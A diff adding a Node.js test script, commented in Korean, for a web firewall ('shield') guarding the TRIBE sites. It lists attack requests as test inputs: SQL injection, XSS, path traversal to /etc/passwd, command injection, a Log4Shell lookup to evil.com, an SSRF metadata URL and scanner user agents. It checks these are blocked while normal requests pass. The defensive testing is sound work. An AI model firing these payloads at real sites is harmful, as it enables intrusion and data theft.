@@ -1,0 +1,174 @@
+/**
+ * 🧪 TRIBE 방패 시험 — `node 방패/시험.mjs`
+ * 공격은 막히고, TRIBE 의 평범한 요청(게임 코드 올리기 · 검색 · 업로드 · 로그인 창문)은 지나가는지 본다.
+ */
+import { 감싸기, 검사, 기억비우기, 기본설정, 통계 } from "./shield.js";
+
+let 통과 = 0, 실패 = 0;
+const 맞나 = (조건, 이름) => {
+  if (조건) 통과++;
+  else {
+    실패++;
+    console.log("  ❌", 이름);
+  }
+};
+
+const 사이트 = "https://tribetv.pages.dev";
+const 요청 = (경로, { method = "GET", headers = {}, body } = {}) =>
+  new Request(경로.startsWith("http") ? 경로 : 사이트 + 경로, { method, headers: { "cf-connecting-ip": "1.2.3.4", "user-agent": "Mozilla/5.0", ...headers }, body });
+
+/** Node 의 Request 는 content-length 를 지우니, 크기 시험은 Worker 가 주는 꼴을 흉내 낸 것으로 */
+const 큰요청 = (경로, 길이) => ({ method: "POST", url: 사이트 + 경로, headers: new Headers({ "cf-connecting-ip": "1.2.3.4", "content-length": String(길이) }) });
+
+/* ── ① 막혀야 하는 것 ── */
+console.log("🛡 공격은 막혀야 해요");
+const 공격들 = [
+  ["/.env", "숨은 파일"],
+  ["/.git/config", "숨은 파일"],
+  ["/wp-admin/install.php", "워드프레스"],
+  ["/phpmyadmin/", "phpmyadmin"],
+  ["/index.php", "php"],
+  ["/backup.sql", "sql 파일"],
+  ["/dev.db", "db 파일"],
+  ["/node_modules/.package-lock.json", "node_modules"],
+  ["/package.json", "package.json"],
+  ["/api/videos?id=1%27%20OR%20%271%27%3D%271", "SQL ' OR '1'='1"],
+  ["/api/videos?id=1 UNION SELECT password FROM tribe_user", "UNION SELECT"],
+  ["/api/videos?id=1;DROP TABLE tribe_user;", "; DROP"],
+  ["/api/videos?id=1' AND pg_sleep(5)--", "pg_sleep"],
+  ["/api/me?x=admin'--", "주석으로 자르기"],
+  ["/api/videos?q=%253Cscript%253Ealert(1)%253C/script%253E", "두 번 감싼 XSS"],
+  ["/search?q=<img src=x onerror=alert(1)>", "img onerror"],
+  ["/search?q=＜script＞", "전각 꺾쇠 XSS"],
+  ["/login?back=javascript:alert(document.cookie)", "javascript: 주소"],
+  ["/api/videos?f=..%2F..%2Fetc%2Fpasswd", "경로 넘기"],
+  ["/api/videos?f=a%00.png", "널 글자"],
+  ["/api/videos?x=a%0d%0aSet-Cookie:%20hack=1", "CRLF"],
+  ["/api/videos?cmd=1;cat /etc/passwd", "명령 주입"],
+  ["/api/videos?x=${jndi:ldap://evil.com/a}", "Log4Shell"],
+  ["/api/videos?__proto__[admin]=1", "프로토타입 오염"],
+  ["/api/videos?url=http://169.254.169.254/latest/meta-data", "SSRF"],
+  ["/api/videos?name={{constructor.constructor('x')()}}", "템플릿 주입"],
+];
+for (const [경로, 이름] of 공격들) {
+  기억비우기();
+  맞나(검사(요청(경로)) !== null, `${이름} 이 안 막혔어요: ${경로}`);
+}
+기억비우기();
+맞나(검사(요청("/", { headers: { "user-agent": "sqlmap/1.7.2#stable (https://sqlmap.org)" } }))?.종류 === "해킹 도구", "sqlmap 이 안 막혔어요");
+맞나(검사(요청("/", { headers: { "user-agent": "Mozilla/5.0 Nuclei - Open-source project" } }))?.종류 === "해킹 도구", "nuclei 가 안 막혔어요");
+맞나(검사(요청("/", { headers: { "x-api-version": "${jndi:ldap://x/a}" } }))?.종류 === "Log4Shell", "머리글 Log4Shell 이 안 막혔어요");
+맞나(검사(요청("/", { method: "PROPFIND" }))?.상태 === 405, "PROPFIND 가 안 막혔어요");
+맞나(
+  검사(요청("/api/videos", { method: "POST", headers: { cookie: "tribe.sid=abc", origin: "https://evil.example.com" }, body: "{}" }))?.종류 === "CSRF",
+  "남의 사이트에서 쿠키 들고 POST 한 게 안 막혔어요",
+);
+맞나(검사(큰요청("/api/videos", 50 * 1024 * 1024))?.상태 === 413, "50MB 몸통이 안 막혔어요");
+
+/* ── ② 지나가야 하는 것 ── */
+console.log("✅ 평범한 TRIBE 요청은 지나가야 해요");
+const 평범 = [
+  "/",
+  "/watch.html?id=3",
+  "/api/videos?id=42",
+  "/api/videos?q=cat 영상",
+  "/api/videos?q=톰 & 제리",
+  "/search?q=%23게임",
+  "/search?q=it's or nothing",
+  "/search?q=\"고양이\" #동물",
+  "/search?q=SQL 이 뭐예요",
+  "/search?q=(이건) and 저건 is good",
+  "/u/console",
+  "/u/backup",
+  "/post/abc123?onboarding=1",
+  "/f/0123456789abcdef0123456789abcdef.mp4",
+  "/.well-known/security.txt",
+  "/api/tribe/sso?back=https%3A%2F%2Ftribetv.pages.dev%2Fwatch.html%3Fid%3D3",
+  "/login?back=https://tribe-art.pages.dev/",
+  "/game/abc?x=1",
+];
+for (const 경로 of 평범) {
+  기억비우기();
+  const r = 검사(요청(경로));
+  맞나(r === null, `평범한 요청이 막혔어요: ${경로} → ${r?.이유}`);
+}
+// 게임토피아 게임 올리기 · TRIBE CODE 코드 저장 — 몸통에 <script> · SQL 이 정상으로 들어간다 (몸통은 안 본다)
+기억비우기();
+맞나(
+  검사(요청("/api/code", { method: "POST", headers: { cookie: "tribe.sid=abc", origin: 사이트, "content-type": "application/json" }, body: JSON.stringify({ code: "<script>alert(1)</script> SELECT * FROM x; DROP TABLE y" }) })) === null,
+  "TRIBE CODE 코드 저장이 막혔어요",
+);
+맞나(검사(큰요청("/api/upload?name=a.mp4&part=0&parts=5", 20 * 1024 * 1024)) === null, "20MB 조각 올리기가 막혔어요");
+// 다른 TRIBE 사이트 · 로그인 창문 · 케이브빌드 허브에서 온 POST
+for (const 출처 of ["https://tribe-login.pages.dev", "https://korean568.github.io", "https://tribeblog.pages.dev", "http://localhost:3000"]) {
+  기억비우기();
+  맞나(검사(요청("/api/sso", { method: "POST", headers: { cookie: "a=b", origin: 출처 }, body: "{}" })) === null, `${출처} 에서 온 POST 가 막혔어요`);
+}
+// 쿠키 없는 서버끼리 요청 (art 의 걸러보기 → 블로그 fl_check)
+기억비우기();
+맞나(검사(요청("https://tribeblog.pages.dev/api/cavebuild", { method: "POST", headers: { origin: "https://anything.example" }, body: "{}" })) === null, "쿠키 없는 서버 요청이 막혔어요");
+// 크론
+기억비우기();
+맞나(검사(요청("https://tribeblog.pages.dev/api/cavebuild/scan", { headers: { authorization: "Bearer x" } })) === null, "크론이 막혔어요");
+
+/* ── ③ 횟수 제한 · 가두기 ── */
+console.log("⏱ 횟수 제한 · 가두기");
+기억비우기();
+let 막힌때 = 0;
+const t0 = 1_000_000;
+for (let i = 1; i <= 70; i++) {
+  const r = 검사(요청("/login", { method: "POST", headers: { origin: "https://tribeblog.pages.dev" } }), 기본설정, t0 + i);
+  if (r && !막힌때) 막힌때 = i;
+}
+맞나(막힌때 === 기본설정.횟수.로그인.한도 + 1, `로그인 ${기본설정.횟수.로그인.한도}번 뒤에 막혀야 하는데 ${막힌때}번째에 막혔어요`);
+맞나(검사(요청("/login", { method: "POST" }), 기본설정, t0 + 기본설정.횟수.로그인.창 + 10) === null, "10분 뒤에는 다시 로그인할 수 있어야 해요");
+맞나(검사(요청("/login", { method: "POST" }, ), 기본설정, t0 + 100, "5.6.7.8") === null, "다른 IP 는 로그인 제한에 안 걸려야 해요");
+
+기억비우기();
+const 앱 = 감싸기({ fetch: async () => new Response("<h1>hi</h1>", { headers: { "content-type": "text/html", "x-powered-by": "Next.js" } }) }, { 사이트: "시험" });
+const 조용히 = console.log;
+console.log = () => {};
+for (let i = 0; i < 8; i++) await 앱.fetch(요청("/.env"), {}, {});
+const 갇힌뒤 = await 앱.fetch(요청("/"), {}, {});
+const 남 = await 앱.fetch(요청("/", { headers: { "cf-connecting-ip": "9.9.9.9" } }), {}, {});
+console.log = 조용히;
+맞나(갇힌뒤.status === 403, "공격 8번 한 IP 는 평범한 요청도 막혀야 해요");
+맞나(남.status === 200, "다른 IP 는 지나가야 해요");
+
+/* ── ④ 보안 머리글 · 지켜보기 · 끄기 ── */
+console.log("📨 보안 머리글 · 모드");
+const h = 남.headers;
+맞나(h.get("x-content-type-options") === "nosniff", "nosniff 가 없어요");
+맞나(/max-age/.test(h.get("strict-transport-security") || ""), "HSTS 가 없어요");
+맞나(/frame-ancestors 'self' .*tribe-gametopia/.test(h.get("content-security-policy") || ""), "frame-ancestors 가 없어요");
+맞나(!h.has("x-powered-by"), "x-powered-by 를 안 지웠어요");
+맞나((await 남.text()) === "<h1>hi</h1>", "몸통이 바뀌었어요");
+
+const 쿠키앱 = 감싸기({ fetch: async () => { const r = new Response("ok"); r.headers.append("set-cookie", "a=1; Path=/; HttpOnly"); r.headers.append("set-cookie", "b=2; Secure"); return r; } });
+const 쿠키 = (await 쿠키앱.fetch(요청("/", { headers: { "cf-connecting-ip": "8.8.8.8" } }), {}, {})).headers.getSetCookie();
+맞나(쿠키.length === 2 && 쿠키.every((c) => /secure/i.test(c)), "쿠키에 Secure 가 안 붙었어요: " + 쿠키.join(" | "));
+
+console.log = () => {};
+const 지켜 = await 앱.fetch(요청("/.env", { headers: { "cf-connecting-ip": "7.7.7.7" } }), { SHIELD_MODE: "지켜보기" }, {});
+const 꺼짐 = await 앱.fetch(요청("/.env", { headers: { "cf-connecting-ip": "7.7.7.8" } }), { SHIELD_OFF: "1" }, {});
+const api막음 = await 앱.fetch(요청("/api/x?id=1 union select 1", { headers: { "cf-connecting-ip": "7.7.7.9" } }), {}, {});
+const 영영 = await 앱.fetch(요청("/", { headers: { "cf-connecting-ip": "6.6.6.6" } }), { SHIELD_BLOCK_IPS: "6.6.6.6, 1.1.1.1" }, {});
+console.log = 조용히;
+맞나(지켜.status === 200, "지켜보기 모드는 막지 않아야 해요");
+맞나(꺼짐.status === 200, "SHIELD_OFF=1 이면 꺼져야 해요");
+맞나(api막음.status === 403 && (await api막음.json()).error.includes("SQL"), "api 는 JSON 으로 막아야 해요");
+맞나(영영.status === 403, "SHIELD_BLOCK_IPS 가 안 먹어요");
+
+// 창문(tribe-login)이 보낸 진짜 IP — 열쇠가 맞을 때만 믿는다
+const { 진짜IP } = await import("./shield.js");
+const 창문요청 = (열쇠) => 요청("/login", { headers: { "cf-connecting-ip": "10.0.0.1", "x-tribe-shield-ip": "3.3.3.3", "x-tribe-shield-key": 열쇠 } });
+맞나(진짜IP(창문요청("secret"), { SHIELD_PROXY_KEY: "secret" }) === "3.3.3.3", "열쇠가 맞으면 창문이 적은 IP 를 믿어야 해요");
+맞나(진짜IP(창문요청("wrong"), { SHIELD_PROXY_KEY: "secret" }) === "10.0.0.1", "열쇠가 틀리면 적힌 IP 를 믿으면 안 돼요");
+맞나(진짜IP(창문요청("secret"), {}) === "10.0.0.1", "열쇠를 안 정했으면 적힌 IP 를 믿으면 안 돼요");
+
+// scheduled 같은 다른 것은 그대로
+const 크론앱 = 감싸기({ fetch: async () => new Response("x"), scheduled: () => "크론" });
+맞나(크론앱.scheduled() === "크론", "scheduled 가 사라졌어요");
+
+console.log(`\n${실패 ? "❌" : "✅"} ${통과}개 통과 · ${실패}개 실패  (통계: 본 것 ${통계.본것} · 막은 것 ${통계.막은것})`);
+process.exit(실패 ? 1 : 0);
